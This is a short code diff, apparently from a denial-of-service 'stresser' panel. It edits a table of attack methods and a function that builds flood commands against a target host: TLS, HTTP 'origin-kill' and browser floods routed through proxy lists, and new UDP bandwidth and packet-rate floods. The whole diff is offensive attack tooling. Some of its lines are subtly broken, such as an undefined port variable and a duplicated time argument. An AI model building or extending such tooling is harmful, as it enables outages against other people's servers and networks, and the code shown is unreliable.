@@ -19,8 +19,8 @@ const methods = {
   SPACE: 'flh',
   SCRAPE: 'sc.js',
   BROWSER: 'browser.js',
-  ZLH: 'test',
-  TSN: 'flh',
+  UDPGBPS: 'new',
+  UDPPPS: 'new',
   FLH: 'flh',
   FLOODX: 'floodx.js',
 };
@@ -39,9 +39,9 @@ function generateCommand(method, host, time) {
     case 'TLSV2':     return `node tlsv2.js ${host} ${time} 64 4 proxy.txt`;
     case 'SPACE':     return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'SCRAPE':    return `node sc.js`;
-    case 'TSN':        return `./flh ${host} ${time} 32 4 proxy.txt --tsunami`;
+    case 'UDPGBPS':        return `./new ${host} ${time} ${time} 32 --bw`;
     case 'BROWSER':   return `node browser.js ${host} ${time} 2 1 3`;
-    case 'ZLH':       return `./test ${host} ${time} 32 4 px.txt --method GET --blast`;
+    case 'UDPPPS':       return `./new ${host} ${port} ${time} 32 --pps`;
     case 'FLH': return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'PRIVZ':     return `./priv-z -target ${host} -time ${time} -rate 10000 -threads 512`;
     default:          return null;
